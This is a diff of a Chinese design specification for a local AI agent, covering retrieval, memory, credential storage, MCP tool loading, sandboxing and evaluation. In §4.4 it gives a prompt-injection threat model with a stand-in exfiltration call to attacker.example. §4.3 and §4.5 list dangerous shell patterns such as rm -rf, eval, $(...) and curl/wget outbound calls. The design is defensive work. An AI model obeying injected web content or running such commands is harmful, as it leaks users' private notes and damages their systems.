+   - **边界优先级**：Markdown 严格按标题层级（`H1 -> H2 -> H3 -> 空行段落 -> 句子`）切分；PDF 按页及自然段切分并强制绑定 `page_num` / 跨页 `page_range`；
+   - **原子块保护**：代码块、Markdown 表格、公式块禁止从中间腰斩（单块上限放宽至 1200 tokens）；
+   - **尺寸与重叠**：目标 **350–600 tokens**，常规上限 800 tokens；同章节相邻块保留约 15% 重叠，跨大章节不重叠；$< 80$ 字碎片自动并入同级相邻段；
+   - **确定性结构前缀**：入索引前全量拼接 `[文档: {title} | 路径: {rel_path} | 章节: {h1 > h2 > h3} | 页码: {page_range} | 标签: {tags} | 更新: {date}]`（零 LLM 成本）。
+3. **单库 `index/knowledge.sqlite` 混合检索与增量同步**：
+   - **运行时选型前置核查（1A 开工第一项）与中文预分词**：开工前先在 Windows 环境核查确认 ① SQLite 驱动（优先 `node:sqlite`，备选 `better-sqlite3`）对 `FTS5` 与 `loadExtension` 加载 `sqlite-vec` 预编译 DLL 的支持；② 运行环境 `Intl.Segmenter('zh-CN', { granularity: 'word' })` 可用（含 full-icu；若打包 standalone 二进制须单独验证）。应用层预分词避开的是中文分词扩展的编译与 ABI 坑，写入 FTS5 影子列 `content_segmented`（主表保留原始正文）；`sqlite-vec` 仍作为预编译 DLL 随包分发并在 `/doctor` 检查加载状态。**FTS5 查询转义**：用户查询经分词后，每个词元以双引号包裹并转义内部引号，禁止将原始用户输入直接拼入 `MATCH`。
+   - **单库事务混合检索流水线**：FTS5（稀疏路）与 `sqlite-vec`（本地 Ollama `bge-m3` 稠密路）同驻 `index/knowledge.sqlite`：
+     1. 可选元数据预过滤（`type`、目录、标签、时间区间）；
+     2. 双路并行召回：FTS5 Top-30 + `sqlite-vec` Top-30；
+     3. 本地 RRF 融合（`k = 60`，默认 `0.5 / 0.5`，精确路径/代码/引号提高 BM25 权重）取 Top-20；
+     4. **国内第三方云端 Rerank（硬超时 3 秒）** 精排输出 **Top-5 至 Top-8**；若未配置、离线或超时 3 秒，静默回退本地 RRF Top-K 并在调试信息中标注，绝不阻塞失败；
+     5. 合并同文档相邻命中块，强制附带 `path`、`section`、`page_range` 与上下文摘要。
+   - **`file_manifest` 轻量化增量同步**：不在 Windows 上启动易漏事件或占文件句柄的 `fs.watch` 常驻监听进程；在 `index/knowledge.sqlite` 中维护 `file_manifest (path, mtime_ms, size, sha256)` 表，于 **`session_start` 后台异步扫描一次**，同时提供手动 **`/reindex`** 命令——仅对 `mtime` 或 `size` 变动的文件计算 `sha256` 重建分块，对外部已删除文件在单库事务内级联清理 FTS5 与向量记录。
+4. **Agentic RAG 工具接口与 `PA-CTX-05` 锚点校验**：
+   - `search_knowledge(query, type?, dir?, tags?, top_k?)`（支持 `type: "experience"` 走不切块无衰减通道）
+   - `memory_search(query, options?)` & `memory_get(id, includeRaw?)`
+   - `browse_knowledge_index(dir?)`（读取目录级 L0/L1 概览 `_index.md` 及轻量 `experience` 目录）
+   - **事实/推断/假设区分（`KNO-005`）**：基于检索结果作答时，显式区分有出处支撑的事实、模型推断与未验证假设。
+   - **引用锚点确定性校验（`PA-CTX-05`，保流式防重试死循环）**：要求模型引用资料使用统一结构化锚点（如 `[来源: notes/foo.md#H2]`、`[来源: raw_pdfs/bar.pdf#p12]`、`[来源: https://...]`）；代码层**仅校验确定性锚点存在性**（路径/URL 是否存在于当前会话 `SourceIndex`、页码或标题锚点是否在元数据有效范围内），不对正常语义转述做原文逐字比对。TUI 保持正常流式输出，生成完毕后 5ms 内完成校验——若发现编造路径或越界页码，不推翻整段重跑思考链，而是在回复末尾追加醒目的 **`[引用核验警告: 以下引用未在本次检索证据中命中 — ...]`**（仅在显式严格报告模式下允许最多 1 次轻量修正）。
 
 ### 3.4 更新审批、用户记忆控制与凭证底线
 
-- **分级更新策略**：Layer 2 情景事件日志（只增不改）会话结束自动追加；修改 Layer 1 核心偏好或已有 Markdown 笔记正文时，写入工作分支/草稿区并经人工确认后合入 Git 主分支（随时可回滚）。
-- **记忆用户控制（`MEM-005`）**：除直接编辑 Git 仓库内文件外，提供显式用户命令（如 `/memory list|show|edit|delete|off|on`）查看、修改、删除或关闭记忆；关闭记忆后，后续运行既不注入 `<user_profile>`，也不自动追加新事件记忆。
-- **敏感凭证底线（`MEM-007`、`SEC-008`）**：本期暂不启用通用隐私目录隔离与全量 PII 脱敏流水线，但**强制禁止将 API Key、Token、密码、私钥等明文凭证写入 `knowledge/memory/`（`profile` / `events`）、`evidence/traces/` 日志或输出文件**，写前须经过确定性凭证扫描拦截或脱敏。
+- **单仓无分支更新策略**：保持 `knowledge/` 单一 Git 仓库常驻 `main` 分支，彻底消灭后台静默记记忆与切分支改笔记的 Git 冲突。M1 核心画像与 M2 情景记忆经各自受控通道静默增量落盘，后台提交**严格只对本次写入的具体文件路径执行 `git add -- <paths>` 后再 `git commit`**（严禁 `git add -A`），遇 `.git/index.lock` 冲突退避重试 3 次，仍失败则记 `LOCK_TIMEOUT` 延后至下次写入合并提交；**修改已有 Markdown 笔记正文时不再切换 Git 分支**，统一在 TUI 内展示 `renderDiff` 预览，经人工确认后直接落盘并顺手创建一条限定路径的 Git commit 作为回滚点。
+- **记忆用户控制（`MEM-005`）**：除直接编辑 Git 仓库内文件外，提供完整显式命令集：
+  - M1 画像控制：`/memory list [--suppressed]`、`/memory show|edit|delete|lock|off|on`、`/memory undo [mutation_id]`（基于 `profile_mutations` 真逆向恢复最近一次或指定 M1 静默变更，撤销 `ADD`/`UPDATE` 写抑制表，撤销 `DELETE` 不拉黑）、`/memory unsuppress <id>`（查看与解除误拉黑项）；支持对话内即时撤回（“别记这个”）同步清理画像与候选池；
+  - M2 情景控制：`/memory events [query]`（查看/检索近期情景卡片）、`/memory forget <evt_id>`（向当月 JSONL 追加 `op: "DELETE"` 墓碑事件并立刻更新索引）、`/memory flush`（手动触发当前活跃主干蒸馏）；
+  - 关闭记忆（`/memory off`）后，后续运行不注入 `<user_profile>` 与 `<memory_toc>`，也不自动追加新记忆。
+- **明文凭证防泄露底线（`PA-SEC-04`、`MEM-007`、`SEC-008`）**：移除强标识 PII 拦截与本地隐私隔离分流（原 `cloud: deny` 等），**严格保留明文凭证防泄露底线**——强制禁止将 API Key、Token、密码、私钥等明文凭证写入 `knowledge/memory/`（`profile` / `events`）、`state/`、`evidence/traces/` 或交付输出文件，写前及外发检索片段均须经过确定性凭证扫描拦截或脱敏。
+- **凭证安全存储（`PA-SEC-08`）**：DeepSeek、云端 Rerank、云端视觉、GLM Judge、搜索等 API Key 使用 Windows DPAPI（`CurrentUser` 作用域）加密后存入 `%APPDATA%\pi-assistant\credentials.dat`，不放在工作区内、不进 Git、不随账号同步。**实现路径**优先调用 Windows 自带 PowerShell 的 `[System.Security.Cryptography.ProtectedData]::Protect/Unprotect`（零 npm 原生依赖，明文/密文一律经 `stdin`/`stdout` 传输，严禁出现在命令行参数中）。进程启动时一次性解密缓存在主进程内存，解密失败时提示重新录入；不写入 `pi` 明文 `auth.json` 或环境变量，运行时通过 `pi` 的 provider / API Key 解析扩展点动态注入；`assistant.config.json` 仅存凭据引用（如 `credentialRef: "pi-assistant/deepseek"`），检测到明文 Key 立即报错并提示迁移；提供 `/credentials set|list|remove`（`list` 不回显值）；凭证绝不传入沙箱、Sidecar、钩子及其他子进程（启动子进程前从环境变量剔除已登记凭证名）。
+- **云端通道透明告知**：`/setup` 与 `/doctor` 清晰列出各云端通道（DeepSeek 主/异步模型、云端 Rerank、云端视觉/OCR、GLM Judge、联网搜索）的启用状态与数据流向，确保用户透明知情并可随时通过配置或 `/memory` 管理。
+
+### 3.5 分级 `/setup` 初始化与 `/doctor` 一键体检（`PA-MEM-04`）
+
+- **分级可跳过、幂等可重入的 `/setup` 向导**：
+  - **1A 必填三项**：① 配置并校验 DeepSeek API Key（DPAPI 加密落盘）；② 校验本机 Ollama 连通性与 `qwen3-4b`、`bge-m3` 就绪状态；③ 初始化四区目录（`evidence/`、`knowledge/`、`state/`、`index/`）与 `knowledge/` Git 仓库；
+  - **按需可跳过项**：云端 Rerank Key、1B 云端视觉/OCR Key、1C GLM Judge Key 与 Docker 沙箱环境均允许跳过（未配置时自动降级，后续随时重跑 `/setup` 补齐）；
+  - **首次批量建索引**：扫描既有笔记数量、格式分布与扫描页数并预估耗时，基于 `file_manifest` 按批次持久化进度，支持中断断点续建、限速避免占满 Ollama/CPU，并输出完整导入报告（成功 / 失败 / 跳过 / 不支持格式清单）。
+- **新增 `/doctor` 一键体检命令（1A）**：确定性检查 DeepSeek/Rerank 连通性、DPAPI 凭证加解密状态（检出 `pi` 明文 `auth.json` 或环境变量存在同 provider Key 时告警迁移）、Ollama 显存模型状态（`qwen3-4b`/`bge-m3`）、`sqlite-vec` 扩展加载与 `index/knowledge.sqlite`/`memory_index.sqlite` 完整性、`state/state.sqlite` 健康度与 M1 画像容量超限检查，以及 `knowledge/memory/` Git 工作区是否干净（`knowledge/notes/` 存在未提交改动仅中性提示，不判为异常）；异常时输出标准 `AssistantErrorCode` 与修复建议。
 
 ---
 
@@ -209,17 +357,25 @@ assistant-workspace/
   - 有副作用的工具（文件写/改/删、外部 API 写操作、二期外部连接器写入）必须支持**幂等键或执行前状态检查**，防止瞬态重试或任务恢复引发重复副作用。
 - **复用 `pi` 核心工具**：`read`（支持 offset/limit 与显式截断提示）、`grep`、`find`、`ls`、`write`、`edit`、`bash`（及容器化执行器）。
 - **新增专用工具**：
-  - 上下文与状态：`todo`、`search_session_history`
-  - 知识与记忆：`search_knowledge`、`search_memory`、`browse_knowledge_index`
-  - 外部调研：`web_search`、`fetch_url`（结果走 L1 落盘 + `<external_content source="...">` 来源包裹）
+  - 上下文与状态：`todo`、`task_criteria`、`search_session_history`
+  - 宿主机受控操作：`host_git`、`open_with_default_app`、`clipboard_read` / `clipboard_write`（见 §4.5）
+  - 知识与记忆：`search_knowledge`、`memory_search`、`memory_get`、`browse_knowledge_index`
+  - 外部调研：`web_search`、`fetch_url`（结果走 C1 落盘 + `<external_content source="...">` 来源包裹）
   - 多模态感知：`analyze_visual(file_path, question, page?)`（针对 PDF 复杂图表/扫描页/截图，内部调用**云端视觉 API**，仅返回针对问题的精炼文本分析，不将原图塞满 DeepSeek 主上下文；须校验**媒体输入上限 `MM-004`**：限制允许的图片/PDF 格式、单文件体积与单次最大页数，超限直接拒绝并明确说明限制）
   - 人工协作：`request_human_approval` / `request_human_input`（暂停等待人工确认，审批绑定动作快照并关联 `runId` 留存审计与批准/拒绝理由供第 9 章进化学习）
 - **数据处理边界**：CSV/Excel/JSON/PDF 批量清洗与统计不拆成一堆专用工具，统一由 Agent 在 Docker 沙箱内写 Python 脚本执行 + 配合“数据处理 Skill”。
 
-### 4.2 外部生态扩展策略
+### 4.2 外部生态扩展策略与工具延迟加载
 
 - **CLI + Skills 优先**：自定义能力优先封装为本地脚本/CLI + `SKILL.md`。
-- **MCP 按需代理接入与权限撤销（`SEC-012`）**：保留 `pi` 的 MCP 扩展能力，必须采用 **延迟启动 + 代理工具按需发现**（会话启动只暴露轻量索引，按需将目标工具 schema 追加到轨迹末尾），防止静态前缀膨胀与 KV Cache 失效；同时提供命令查看已授予的 MCP/外部连接器权限范围与一键撤销授权（撤销后新调用立即拒绝；一期覆盖 MCP，二期同步覆盖邮件/日历等连接器）。
+- **工具延迟加载、按需检索与 MCP 治理（`PA-TLS-03`、`SEC-012`）**：
+  - **直接复用 `pi` 原生机制**：直接启用 `pi` 公开导出的 `createMcpExtension`（原生支持后台连接、`/mcp` 管理 UI 与 `tool_call`/`tool_result` 安全钩子）与 `createToolSearchExtension`，复用 `pi` 原生 `exposure: "deferred"`、`pi.setActiveTools()`（transcript `toolsAdded` 增量声明）与内置 `tool_search` / `ToolRanker` 接口，不自研 `mcp_call` 代理转发工具与重复 BM25；命中工具通过 `setActiveTools()` 原生激活并写入轨迹，天然保持会话黏性且在对话压缩、`/tree` 分支与跨进程恢复后不丢失。
+  - **MCP 强制延迟与本地分级策略**：外部 MCP Server 工具**默认强制 `exposure: "deferred"`**（延迟启动与按需发现，不受工具总数 `< 20` 限制）；本地扩展工具按规模分级：
+    - **L0（`< 20` 且总 Schema Token 低于阈值）**：本地工具全量注入；
+    - **L1（`20–150`）**：直接复用 `pi` 原生 `Bm25Ranker`（精确名称/前缀匹配优先 + `Intl.Segmenter` 中英文分词 + 驼峰/符号标识符拆词，`< 10ms`）；
+    - **L2（`> 150`）**：通过自定义 `ToolRanker` 复用本地 Ollama `bge-m3` 嵌入 + RRF（`k = 60`）混合召回（可选接 Rerank）。
+  - **冷启动可发现性与缓存约束**：静态前缀仅注入极简能力目录（`命名空间 / MCP Server 名 + 一句话能力摘要`，不含具体工具 Schema）；已激活工具严格只追加不重排（支持 `supportsMidConvoToolAdditions` 的模型零缓存失效，DeepSeek 等仅首次激活新工具当轮触发一次前缀重算，后续轮次恢复缓存命中）。
+  - **治理、安全联动与防呆**：被 `/tools disable` 停用或 `/mcp revoke` 撤销授权的工具实时从活跃集与可检索池剔除；延迟加载工具须带齐风险等级与权限范围元数据，激活后自动接入四层安全与 Sidecar 审批；检索空结果或低于阈值时返回可用命名空间列表并限制连续空搜次数（默认 2 次）；同时提供 `/mcp permissions` 与 `/mcp revoke <server>` 查看和一键撤销授权（一期覆盖 MCP，二期同步覆盖邮件/日历等连接器）。
 - **供应链门槛**：接入任何第三方 Skill 或 MCP 前必须人工审查其描述与脚本内容并锁定版本，禁止静默自动更新。
 
 ### 4.3 四层执行安全与可回滚设计（一期全量落地）
@@ -242,13 +398,30 @@ assistant-workspace/
    - **异常 Fail-Closed**：当本地 Ollama Sidecar 不可达、超时、返回非法结果，或前置策略钩子/授权状态不确定时，高风险操作一律 **fail-closed**（直接阻断或强制升级为人工两段式确认，绝不静默放行）；
    - 结合命令语义解析拦截变形危险命令（如 `find -exec rm`、`$(echo rm)`、`curl -o`）；连续被 Sidecar 拒绝触发熔断，交还人工裁决。
 
+### 4.4 宿主侧外联出口管控（`PA-SEC-06`）
+
+问题：Docker 沙箱默认断网，但 `web_search`、`fetch_url` 与 MCP 连接器运行在宿主机。例如模型读入一个含注入指令的网页后，调用 `fetch_url("https://attacker.example/?d=<笔记片段>")`，私有数据即被带出。私有数据、不可信内容与对外通信三者同时存在就构成外传通道，必须在出口处用代码拦截：
+
+- **污染标记**：会话读入不可信外部内容（`fetch_url` 结果、外部 PDF/网页、MCP 返回）后，当前 `TaskRun` 置 `tainted`，显示在 `<agent_status>` 与 TUI；
+- **出站参数检查**：`fetch_url`、`web_search` 与 MCP 外部调用发出前，确定性检查 URL 查询串、路径与请求体：长度上限、高熵串检测、与本会话已读私有内容（`knowledge/`、`evidence/`）的片段重合检测、凭证扫描；命中即阻断并转层 3 两段式确认；
+- **域名策略**：支持域名白名单/黑名单；`tainted` 状态下首次访问白名单外域名需人工确认；
+- **只读抓取**：`fetch_url` 只允许 GET，不携带 Cookie 或凭证，不跟随到非 http(s) 协议的重定向；
+- 拦截与放行记录写入 Trace，关联 `runId`。
+
+### 4.5 宿主机命令执行策略（`PA-SEC-09`）
+
+- **默认路由**：脚本、数据处理与通用 Shell 命令一律进入 Docker 沙箱（§5.1）。
+- **宿主机白名单工具**：必须在宿主机执行的操作以专用工具暴露，不开放任意 Shell：`host_git`（限定 `knowledge/` 与任务工作目录，拒绝 `push --force` 与修改 remote）、`open_with_default_app`（只读打开交付物）、`clipboard_read`（可能含敏感内容，结果经凭证扫描）、`clipboard_write`；每个工具按 §4.1 声明风险等级。
+- **Shell 选择**：沙箱关闭或确需在宿主机执行任意命令时，统一使用 Git Bash，与 `pi` 原生 `bash` 工具在 Windows 上的行为一致；Git Bash 不可用时宿主任意命令通道 fail-closed（拒绝执行），由 `/doctor` 报告；按 `high_impact` 处理，强制走层 3 两段式确认与层 4 Sidecar。
+- **Bash 语义检测**：识别 `rm -rf`、`eval`、`$(...)` / 反引号拼接、`curl` / `wget` 外联、`find -exec` 等高危模式；Git Bash 可直接调用 Windows 程序，因此对嵌套的 `powershell` / `pwsh` / `cmd /c` 调用一律按高危处理并展开其参数检测；工具边界统一处理 MSYS 路径转换（`/c/Users/...` 与 `C:\Users\...`），路径边界校验以转换后的 Windows 绝对路径为准；输入输出编码统一 UTF-8。
+
 ---
 
 ## 5. Coding Agent、Windows Docker 沙箱与交付规范（第 5 章）
 
 ### 5.1 Windows + Docker 代码执行沙箱
 
-- **隔离形态**：代码执行与本地数据处理默认统一在 **Windows Docker 容器沙箱** 内运行（预构建含 `pandas`、`openpyxl`、`pymupdf`、`duckdb`、`sympy`、`matplotlib` 等常用库的数据分析镜像），绝不把 `python venv` 当作沙箱。
+- **隔离形态**：代码执行与本地数据处理默认统一在 **Windows Docker 容器沙箱** 内运行（预构建含 `pandas`、`openpyxl`、`pymupdf`、`duckdb`、`sympy`、`matplotlib` 等常用库的数据分析镜像），绝不把 `python venv` 当作沙箱。实现层面通过 `DockerBashOperations` 注入 `pi` 导出的 `createBashToolDefinition(cwd, { operations })`，直接复用原生 `bash` 工具的 schema、流式输出与截断逻辑。
 - **四条硬边界**：
   1. **挂载隔离**：`evidence/` 以只读卷挂载；仅挂载独立的任务可写工作区；宿主机 `~/.ssh`、系统敏感目录及环境变量中的 API Key/Token **绝不挂载或注入沙箱**；
   2. **网络出口默认断网**：容器默认 `--network=none`（切断“读私密数据 -> 注入外传”闭环），仅在人工明确授权时按需开放受控网络；
@@ -263,7 +436,7 @@ assistant-workspace/
 
 ### 5.3 故障恢复策略
 
-- 保留四层故障防护：**流式空闲看门狗（Watchdog）** 防流式静默卡死、瞬态 429/网络异常指数退避静默重试、**重复调用指纹检测** 防无进展死循环、**防死亡螺旋**（异常退出路径禁止再触发调 LLM 的后台钩子）。
+- 保留四层故障防护：**流式空闲看门狗（Watchdog）** 防流式静默卡死、直接复用 `pi` 原生 `RetrySettings` 实现瞬态 429/网络异常指数退避静默重试、**重复调用指纹检测** 防无进展死循环、**防死亡螺旋**（异常退出路径禁止再触发调 LLM 的后台钩子）。
 - **重试与恢复防重入（`TLS-009`、`NFR-003`）**：瞬态重试与异常恢复必须结合副作用工具的幂等键与写前状态检查，保证重试过程不产生重复写盘、重复外部调用或破坏性叠加。
 - **主模型不可用策略**：DeepSeek API 持续报错或限流重试耗尽后，**直接暂停并向用户明确报告错误与已尝试恢复动作**，不做跨厂商自动模型接管。
 
@@ -279,10 +452,10 @@ assistant-workspace/
 ## 6. 交互与异步运行时（第 6 章）
 
 1. **一期：会话内异步 + 跨进程检查点恢复（纯文字 TUI）**
-   - **取消式打断（紧急）**：用户触发中止时，立刻取消流式推理或沙箱进程，并在轨迹中为未完成工具写入显式占位符（如 `[工具已被用户中断，未完成]`，严禁伪造成功），维持同步 API 格式合法；
-   - **队列式补充（常规）**：工具执行期间用户补充输入时先入队，待到达安全点（工具返回）后连同工具结果按 `[未处理事件 i/N]` 编号批量追加，防模型只看最后一条；
+   - **取消式打断与队列式补充**：直接复用 `pi` 原生 `streamingBehavior: "steer" | "followUp"` 中断与排队机制；用户触发中止时，立刻取消流式推理或沙箱进程，并在轨迹中为未完成工具写入显式占位符（如 `[工具已被用户中断，未完成]`，严禁伪造成功），维持同步 API 格式合法；工具执行期间用户补充输入时由 `followUp` 队列在安全点（工具返回）按 `[未处理事件 i/N]` 编号批量注入，防模型只看最后一条；
    - **后台长命令监控**：提供 `monitor_shell` 异步监控长耗时容器命令，仅在完成、报错或命中关键输出时唤醒模型，避免轮询烧 token；
    - **长任务持久化与跨进程重启恢复（`ORC-003`、`UX-005`）**：将 `TaskRun` 状态、活跃 TODO、待审批快照与已完成步骤检查点持久化至本地状态文件；当 `pi` 进程意外退出或重启时，用户可通过历史运行入口查看状态，对可恢复任务从检查点安全续跑（结合幂等键防重入），对无法恢复的执行上下文（如已销毁的临时容器进程）明确标记不可恢复原因与已完成部分（状态置为 `partially_completed` 或 `failed`）。
+   - **Headless 脚本模式（`PA-RUN-04`）**：复用 `pi` 的 print / JSON / RPC 运行模式，提供 `pi-assistant run --prompt <text> [--json] [--session <id>]` 供批处理脚本与 Windows 计划任务调用，输出最终结果、`runId` 与 `TaskRun` 终态（JSON 模式为结构化输出）；无人值守时任何需要人工审批或输入的步骤一律 fail-closed 拒绝，并以 `partially_completed` / `failed` 附原因退出，不挂起等待；进程退出码区分完成、部分完成、失败与预算超限。
 2. **二期预留**：
    - 本地轻事件源（目录监听自动增量建 RAG 索引、Cron 定时任务、Windows 桌面 Toast 通知）；
    - 远程 IM/邮件多渠道（随场景 C）；
@@ -299,14 +472,15 @@ assistant-workspace/
   1. 精确术语/路径/代码符号（测 BM25）；
   2. 模糊概念/同义表达（测 `bge-m3` 语义）；
   3. 跨页/含指代的 PDF 片段（测切分 + 上下文前缀）；
-  4. 跨会话冲突记忆（测 Layer 2 `events/` 时间与 `supersedes` 排序）。
+  4. 跨会话冲突记忆（测 M2 情景记忆 `events/` 时间与 `supersedes` 排序）。
 - **验收指标与消融**：确定性脚本自动输出 **`recall@5`、`recall@10`、`MRR`、`nDCG@10`、检索失败率（未进 Top-20）与延迟**，一键跑通四组消融对照（纯 BM25 / 纯向量 / 混合 RRF / 混合 + Rerank），用实测数据定参数。
 
 ### 7.2 两层 Agent 回归评估集（复用 `packages/evals` Docker 环境）
 
 1. **端到端回归集（初期 15–20 题）**：覆盖场景 A（整理笔记、补双链、留 PDF 页码出处）与场景 B（沙箱清洗数据、硬规则校验、生成单文件 HTML 报告），每次运行前重置容器环境，优先采用确定性代码断言终态。
 2. **轨迹前缀边界集（初期 10–15 题）**：冻结历史上下文到关键决策点，验证下一步动作落在“可接受动作集合”且未触发“禁止动作”，重点覆盖：模糊需求先澄清、压缩后硬约束不丢、当前显式指令覆盖旧偏好、高危/越界操作触发确认。
-3. **指标口径与评判机制**：
+3. **核心用户画像离线评测集**：构建包含显式声明、隐式线索、状态冲突、用户删除防复生与纯闲聊/假设/第三方负样本的黄金评测集，采用确定性校验 + 异源 LLM-as-a-Judge 自动化度量：**准确率（Precision）$\ge 92\%$**、**召回率（Recall）**、**负样本误写入率 $\le 3\%$**。
+4. **指标口径与评判机制**：
    - 常规能力看 `Pass@1`；安全与核心纪律（不改只读区、不伪造出处）看 **`Pass^3`（连续 3 次 0 失误）**；
    - **评判分工**：能代码断言的绝不用 LLM；开放质量维度（摘要清晰度、HTML 可读性、是否清晰区分事实/推断/未验证假设等）采用 **多维度 Rubric + 幻觉一票否决（Veto）**，由 **非 DeepSeek 的异源模型担任 LLM-as-a-Judge**。
 
@@ -314,12 +488,13 @@ assistant-workspace/
 
 - **本地 Trace 账本**：所有记录统一关联 `runId`（`MOD-007`、`SEC-009`），记录每次会话与调用的输入/输出/思考 token、**DeepSeek Prompt Cache 命中率**、单轮与总耗时、工具成功率、RAG 召回明细、Sidecar 拦截与人工审批审计记录（含策略版本、动作快照与决定）及估算费用；**落盘前强制过滤明文 API Key/Token/密码等敏感凭证（`SEC-008`）**。
 - **预算护栏**：配置单次任务最大迭代轮次、最大执行时长、最大工具调用数与费用提醒阈值，达到上限后以 `budget_exceeded` 状态安全停止并输出已完成摘要，防异常循环烧钱。
+- **长期预算与成本查询（`PA-EVAL-02`）**：按自然日、自然月配置费用上限与提醒比例（如 80%），跨会话累计；触顶后拒绝启动新任务并说明原因，进行中的任务以 `budget_exceeded` 安全停止；提供 `/cost [today|month|run <runId>]`，按模型、通道（主模型 / 视觉 / Judge / 搜索）与任务汇总费用、token 与缓存命中率。
 - **留存与清理（`SEC-011`、`NFR-008`）**：支持为 `evidence/traces/`、`evidence/artifacts/` 与 `.pi/backups/` 配置留存期限与清理命令，按期清理过期临时运行数据而不触碰 `knowledge/`。
 - **失败回流（`/feedback`）**：使用中遇到翻车（漏约束、做错、“做对了但说错了”）时，执行 `/feedback <简述>` 标记当前轨迹，离线定位首个错误步骤并沉淀为新的轨迹前缀回归用例。
 
 ### 7.4 可消融架构与提示词快照
 
-- **独立特性开关**：状态栏、L2 微压缩、Reranker、Sidecar 等核心模块均可通过配置独立开关，支持单变量配对消融验证（如核对压缩与 Prompt Cache 命中是否互相抵消）。
+- **独立特性开关**：状态栏、C1/C2 压缩、Reranker、Sidecar 等核心模块均可通过配置独立开关，支持单变量配对消融验证（如核对压缩与 Prompt Cache 命中是否互相抵消）。
 - **静态前缀快照**：支持确定性导出当前渲染后的完整 System Prompt 与工具清单快照纳入 Git，每次改动前后在回归集跑配对对比。
 
 ---
@@ -351,7 +526,7 @@ assistant-workspace/
 
 ### 9.3 安全红线、效果跟踪与二期修剪
 
-- **不可自改的可信根**：外部网页/PDF 内容严禁未经人审进入 Skill 或指令；进化模块无权修改安全护栏/Sidecar 规则、第 7 章黄金评估集与断言脚本、以及主分支稳定版本；一期所有三类提案均须跑通 **边界集 + 保留集** 并经人工确认 diff 后合入 Git，随时一键回滚。
+- **不可自改的可信根**：外部网页/PDF 内容严禁未经人审进入 Skill 或指令；进化模块无权修改安全护栏/Sidecar 规则、外联域名策略与用户钩子配置、第 7 章黄金评估集与断言脚本、以及主分支稳定版本；一期所有三类提案均须跑通 **边界集 + 保留集** 并经人工确认 diff 后合入 Git，随时一键回滚。
 - **进化效果跟踪**：在本地 Trace 账本中统计新经验/Skill 的 **产物激活率** 与 **保留集无退化**，区分“写出来了”与“真正用上且有效”。
 - **长期修剪体检（Curator，二期）**：定期识别长期 0 命中、重复或冲突的经验与 Skill，提出合并、归档或将全局规则下沉至领域 Skill 的清理提案。
 
@@ -381,6 +556,10 @@ assistant-workspace/
    - 清理策略严禁误删用户 `knowledge/` 知识库、已确认的 `profile` 与用户显式归档保留的记录。
 3. **终端可访问性（`NFR-009`）**：`pi` TUI 主流程（输入、查看 TODO、两段式审批选择、打断与恢复）必须完全支持**纯键盘操作**，报错信息保持清晰可读，说明失败原因与建议恢复步骤。
 4. **`pi` 底座版本锁定与升级回归（`NFR-010`）**：严格锁定所依赖的 `pi` 仓库/包版本并记录兼容性清单（`packages/*` 零源码改动）；每次升级 `pi` 底座前须核对 `ExtensionAPI` 与消息协议兼容性，并在升级后运行全量离线单测与第 7 章回归评估集，确保质量、安全与缓存命中率无退化。
+5. **多实例并发写保护（`PA-NFR-02`）**：允许同时运行多个 `pi-assistant` 实例。所有共享可写数据（`events/*.jsonl`、`profile/*.yaml`、`index/*`、`manifest.json`、Trace、检查点、幂等账本、审批票据）通过跨进程文件锁串行写入，锁文件含 PID 与心跳，崩溃残留锁按心跳超时安全接管；索引更新由单写者执行，其他实例只读；JSONL 追加按单行原子写入；获取锁超时时报错并说明占用实例，不静默丢写。
+6. **数据格式版本与迁移（`PA-NFR-03`）**：Profile YAML、Events JSONL、`TaskRun` 检查点、审批票据、Trace 与索引 schema 均携带 `schema_version`；启动时检测版本，旧版本通过显式迁移命令 `/migrate` 升级（先备份后迁移，可回滚），未知的更高版本拒绝写入；`manifest.json` 记录嵌入模型名称与版本、Reranker 版本、分词与切分参数，任一变化时将向量索引标记失效并提示全量重建，禁止新旧向量混用。
+7. **核心用户画像性能与质量指标**：主链路读取延迟 $\le 10\text{ms}$（P99，进程内存缓存读取）；会话结束后异步抽取与合并延迟 $\le 5\text{s}$；`<user_profile>` 注入体积 $\le 1,500\text{ Tokens}$；核心画像准确率（Precision）$\ge 92\%$，纯闲聊/假设负样本误写入率 $\le 3\%$。
+8. **`pi` 仓库先查后建硬约束**：需求说明书中的所有功能点在设计与实现前，必须先检索 `pi` 仓库（`packages/*` 与内置 `extensions/`），确认无现成或相似实现后再行新建，并保留已核查路径与不可复用说明，避免重复实现。
 
 ### 11.2 需求编号与追踪矩阵
 
@@ -391,22 +570,42 @@ assistant-workspace/
 | `PA-RUN-01` | `TaskRun` 统一状态机、唯一 `runId`、`partially_completed` 口径与终止原因（`MOD-007`/`PLN-006`） | 一期 | §1.4 | 状态流转单测 + Trace 按 `runId` 核查 |
 | `PA-RUN-02` | DeepSeek 协议兼容（`reasoning_content`）、流式看门狗、主模型故障暂停报错 | 一期 | §2.1 / §5.3 | 协议与异常注入单测 + TUI 实测 |
 | `PA-CTX-01` | 静态前缀不可变、`<agent_status>` 末尾注入、TUI 实时 TODO 面板与提示词快照 | 一期 | §2.1–§2.3 | 静态前缀哈希单测 + 缓存命中统计 |
-| `PA-CTX-02` | CJK Token 估算、L1–L3 分层压缩、保真四件套、2 次熔断与 `search_session_history` | 一期 | §2.4 | 中文长上下文压缩保真与熔断单测 |
+| `PA-CTX-02` | CJK Token 估算、C1/C2 两层压缩、保真四件套、2 次熔断与 `search_session_history` | 一期 | §2.4 | 中文长上下文压缩保真与熔断单测 |
 | `PA-CTX-03` | 回答区分事实（附出处）、模型推断与未验证假设（`KNO-005`） | 一期 | §2.2 / §3.3 | 提示词快照 + Judge Rubric 校验 |
-| `PA-MEM-01` | 三层目录分离、YAML Profile、ADD-only JSONL Events（`supersedes`）与分级确认更新 | 一期 | §3.1–§3.2 / §3.4 | Schema/冲突链单测 + Git 回滚验证 |
-| `PA-MEM-02` | 会话搜索/重命名/归档/导出/删除与记忆查看/修改/删除/开关命令（`MEM-002`/`MEM-005`） | 一期 | §2.1 / §3.4 | 命令交互与持久化单测 |
+| `PA-MEM-01` | 四区目录分离、M1 核心画像 YAML / 抑制表 / 归档、ADD-only JSONL Events（`supersedes`）与分级更新 | 一期 | §3.1–§3.2 / §3.4 | Schema/冲突链/抑制表单测 + Git 回滚验证 |
+| `PA-MEM-02` | 会话搜索/重命名/归档/导出/删除、记忆按槽位查看/增删改/开关命令与对话内即时撤回（`MEM-002`/`MEM-005`） | 一期 | §2.1 / §3.2 / §3.4 | 命令交互、防复生与持久化单测 |
